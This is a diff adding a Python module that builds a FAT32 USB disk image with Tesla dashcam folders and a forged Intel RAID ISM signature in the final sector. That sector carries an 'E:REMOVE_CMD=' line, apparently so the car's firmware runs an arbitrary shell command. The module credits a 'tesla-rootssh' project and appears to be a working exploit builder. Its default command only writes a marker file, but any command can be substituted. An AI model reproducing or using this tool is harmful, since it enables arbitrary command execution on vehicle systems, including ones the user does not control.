@@ -1,0 +1,234 @@
+# -*- coding: utf-8 -*-
+"""200.x（REMOVE_CMD）触发盘盘面：FAT32 + TeslaCam + 末扇区 Intel ISM 签名 / E:REMOVE_CMD=...
+
+从 特多 build.py 的 fw200.py 移植（只留造盘需要的函数；原文件还带 Mac CLI 写盘那一套）。
+盘面代码源自 SZK01010101010101/tesla-rootssh 的 mac/usbdisk.py（原仓库未声明 license）。
+"""
+import struct
+
+SIG = b"Intel Raid ISM Cfg Sig. "
+assert len(SIG) == 24
+DEFAULT_CMD = b'/bin/sh -c "printf usb-cmd-ok >/run/usb-cmd-marker"'
+
+BPS = 512                 # bytes per sector
+RESERVED = 32             # reserved sectors before FAT (BPB..FSInfo..backup)
+NFATS = 2
+SPC = 1                   # sectors per cluster (cluster = 1 sector = 512B)
+PART_START = 2048
+TAIL = 2048               # unallocated sectors at disk end
+
+
+# ─────────────────────────── 载荷扇区 ───────────────────────────
+def build_payload_sector(cmd: bytes) -> bytes:
+    payload = SIG + b"\n" + b"E:REMOVE_CMD=" + cmd + b"\n"
+    if len(payload) > BPS:
+        raise ValueError(f"命令过长: {len(payload)} > {BPS}")
+    return payload.ljust(BPS, b"\x00")
+
+
+# ─────────────────────────── MBR ───────────────────────────
+def build_mbr(part_start: int, part_size: int) -> bytes:
+    mbr = bytearray(BPS)
+    e = 446
+    mbr[e:e+4] = b"\x00\xfe\xff\xff"           # status + CHS start(占位)
+    mbr[e+4] = 0x0C                             # 类型 FAT32 LBA
+    mbr[e+5:e+8] = b"\xfe\xff\xff"             # CHS end(占位)
+    mbr[e+8:e+12] = struct.pack("<I", part_start)
+    mbr[e+12:e+16] = struct.pack("<I", part_size)
+    mbr[510:512] = b"\x55\xaa"
+    return bytes(mbr)
+
+
+# ─────────────────────────── FAT32 几何 ───────────────────────────
+def fat32_geometry(part_size: int):
+    """按分区大小自动选簇大小(1/2/4/8…)，保证 clusters>=65525 且 FAT32 合法。"""
+    spc = 1
+    while spc <= 64:
+        fat_sz = 1
+        while True:
+            data_sectors = part_size - RESERVED - NFATS * fat_sz
+            if data_sectors <= 0:
+                break
+            clusters = data_sectors // spc
+            need = (clusters + 2) * 4
+            need = (need + BPS - 1) // BPS
+            if need == fat_sz:
+                break
+            fat_sz = need
+        data_start = RESERVED + NFATS * fat_sz
+        clusters = (part_size - data_start) // spc
+        if clusters >= 65525:
+            return fat_sz, data_start, clusters, spc
+        spc *= 2
+    raise ValueError(f"分区太小做不了 FAT32（part={part_size} 扇区），把 --size-mb 调大")
+
+
+# ─────────────────────────── FAT32 结构 ───────────────────────────
+def build_boot_sector(part_start: int, part_size: int, fat_sz: int, label: bytes, spc: int = 1) -> bytes:
+    bs = bytearray(BPS)
+    bs[0:3] = b"\xEB\x58\x90"
+    bs[3:11] = b"MSWIN4.1"
+    struct.pack_into("<H", bs, 0x0B, BPS)
+    bs[0x0D] = spc
+    struct.pack_into("<H", bs, 0x0E, RESERVED)
+    bs[0x10] = NFATS
+    struct.pack_into("<H", bs, 0x11, 0)             # root entries (0 for FAT32)
+    struct.pack_into("<H", bs, 0x13, 0)             # total sectors 16
+    bs[0x15] = 0xF8                                  # media
+    struct.pack_into("<H", bs, 0x16, 0)             # FAT size 16
+    struct.pack_into("<H", bs, 0x18, 63)            # spt
+    struct.pack_into("<H", bs, 0x1A, 255)           # heads
+    struct.pack_into("<I", bs, 0x1C, part_start)    # hidden sectors
+    struct.pack_into("<I", bs, 0x20, part_size)     # total sectors 32
+    struct.pack_into("<I", bs, 0x24, fat_sz)        # FAT size 32
+    struct.pack_into("<H", bs, 0x28, 0)             # ext flags
+    struct.pack_into("<H", bs, 0x2A, 0)             # fs version
+    struct.pack_into("<I", bs, 0x2C, 2)             # root cluster
+    struct.pack_into("<H", bs, 0x30, 1)             # FSInfo sector
+    struct.pack_into("<H", bs, 0x32, 6)             # backup boot sector
+    bs[0x40] = 0x80                                  # drive number
+    bs[0x42] = 0x29                                  # boot signature
+    struct.pack_into("<I", bs, 0x43, 0x7E5A2026)     # volume id
+    bs[0x47:0x52] = label[:11].ljust(11, b" ")       # volume label
+    bs[0x52:0x5A] = b"FAT32   "
+    bs[510:512] = b"\x55\xaa"
+    return bytes(bs)
+
+
+def build_fsinfo(free_count: int = 0xFFFFFFFF, next_free: int = 0xFFFFFFFF) -> bytes:
+    s = bytearray(BPS)
+    struct.pack_into("<I", s, 0, 0x41615252)
+    struct.pack_into("<I", s, 484, 0x61417272)
+    struct.pack_into("<I", s, 488, free_count)
+    struct.pack_into("<I", s, 492, next_free)
+    struct.pack_into("<H", s, 510, 0xAA55)
+    return bytes(s)
+
+
+def dirent(name11: bytes, attr: int, cluster: int, size: int = 0) -> bytes:
+    e = bytearray(32)
+    e[0:11] = name11
+    e[11] = attr
+    # 时间/日期：2026-01-01 00:00:00
+    date = ((2026 - 1980) << 9) | (1 << 5) | 1
+    struct.pack_into("<H", e, 14, 0)        # crt time
+    struct.pack_into("<H", e, 16, date)     # crt date
+    struct.pack_into("<H", e, 18, date)     # last access date
+    struct.pack_into("<H", e, 20, 0)        # cluster hi
+    struct.pack_into("<H", e, 22, 0)        # wrt time
+    struct.pack_into("<H", e, 24, date)     # wrt date
+    struct.pack_into("<H", e, 26, cluster & 0xFFFF)  # cluster lo
+    struct.pack_into("<I", e, 28, size)
+    return bytes(e)
+
+
+def name83(name: str) -> bytes:
+    name = name.upper()
+    base, _, ext = name.partition(".")
+    return (base[:8].ljust(8) + ext[:3].ljust(3)).encode("ascii")
+
+
+def _short_83(longname: str) -> bytes:
+    """为长名生成唯一 8.3 短名：<=8 且无扩展则直接用；否则 6 字符 + ~1。"""
+    up = longname.upper()
+    base, _, ext = up.partition(".")
+    base = "".join(c for c in base if c not in ' "*/:<>?\\|+,;=[]')
+    ext = "".join(c for c in ext if c not in ' "*/:<>?\\|+,;=[]')[:3]
+    if len(base) <= 8 and len(longname) <= 8:
+        return (base.ljust(8) + ext.ljust(3)).encode("ascii")
+    base = base[:6]
+    return (base.ljust(6) + "~1" + ext.ljust(3)).encode("ascii")
+
+
+def _lfn_checksum(short11: bytes) -> int:
+    s = 0
+    for c in short11:
+        s = (((s & 1) << 7) + (s >> 1) + c) & 0xFF
+    return s
+
+
+def _lfn_entries(longname: str, short11: bytes) -> bytes:
+    """生成 LFN 长文件名项（按磁盘顺序=逆序），后面接短名项。"""
+    cs = _lfn_checksum(short11)
+    cus = [ord(ch) for ch in longname]
+    cus.append(0x0000)                          # 终止符
+    while len(cus) % 13 != 0:
+        cus.append(0xFFFF)
+    n = len(cus) // 13
+    # LFN 13 个 UTF-16 字符在项内的三段落位（不连续！）
+    offs = [1, 3, 5, 7, 9, 14, 16, 18, 20, 22, 24, 28, 30]
+    raw = []
+    for i in range(n):
+        seq = i + 1
+        e = bytearray(32)
+        e[0] = seq | (0x40 if seq == n else 0x00)   # 序号，末项置 0x40
+        e[11] = 0x0F                                 # LFN 属性
+        e[12] = 0x00                                 # type
+        e[13] = cs                                   # 短名校验和
+        e[26] = 0x00                                 # first cluster = 0
+        e[27] = 0x00
+        for j in range(13):
+            struct.pack_into("<H", e, offs[j], cus[i * 13 + j])
+        raw.append(bytes(e))
+    raw.reverse()                                # 逆序写盘
+    return b"".join(raw)
+
+
+def dir_entry(longname: str, cluster: int) -> bytes:
+    """长名目录项 = LFN 项 + 8.3 项（attr=目录）。"""
+    short11 = _short_83(longname)
+    return _lfn_entries(longname, short11) + dirent(short11, 0x10, cluster)
+
+
+def build_partition(part_start: int, part_size: int, label: bytes) -> bytes:
+    fat_sz, data_start, clusters, spc = fat32_geometry(part_size)
+    part = bytearray(part_size * BPS)
+
+    def wrt(lba_in_part, data):
+        off = lba_in_part * BPS
+        part[off:off + len(data)] = data
+
+    bs = build_boot_sector(part_start, part_size, fat_sz, label, spc)
+    wrt(0, bs)
+    free = clusters - 5
+    wrt(1, build_fsinfo(free, 7))
+    wrt(6, bs)                      # 备份引导
+    wrt(7, build_fsinfo(free, 7))   # 备份 FSInfo
+
+    # ── FAT ──
+    fat = bytearray(fat_sz * BPS)
+    struct.pack_into("<I", fat, 0, 0x0FFFFFF8)
+    struct.pack_into("<I", fat, 4, 0x0FFFFFFF)
+    # 预留簇: 2=根, 3=TESLACAM, 4=RECENTCLIPS, 5=SAVEDCLIPS, 6=SENTRYCLIPS
+    for c in (2, 3, 4, 5, 6):
+        struct.pack_into("<I", fat, c * 4, 0x0FFFFFFF)
+    wrt(RESERVED, bytes(fat))                 # FAT#1
+    wrt(RESERVED + fat_sz, bytes(fat))        # FAT#2
+
+    def cluster_lba(c):
+        return data_start + (c - 2) * spc
+
+    def write_dir(c, entries: bytes):
+        buf = entries.ljust(spc * BPS, b"\x00")
+        wrt(cluster_lba(c), buf)
+
+    # 根目录：TeslaCam（带 LFN 精确大小写）
+    root = dir_entry("TeslaCam", 3)
+    write_dir(2, root)
+
+    # TeslaCam：必须含 . 和 ..，再放三个子目录
+    tc = (dirent(b".          ", 0x10, 3)          # . -> 自身 cluster 3
+          + dirent(b"..         ", 0x10, 0)        # .. -> 根(按规范写 0)
+          + dir_entry("RecentClips", 4)
+          + dir_entry("SavedClips", 5)
+          + dir_entry("SentryClips", 6))
+    write_dir(3, tc)
+
+    # 各子目录：. 和 ..
+    for c in (4, 5, 6):
+        d = dirent(b".          ", 0x10, c) + dirent(b"..         ", 0x10, 3)
+        write_dir(c, d)
+
+    return bytes(part)
+
+
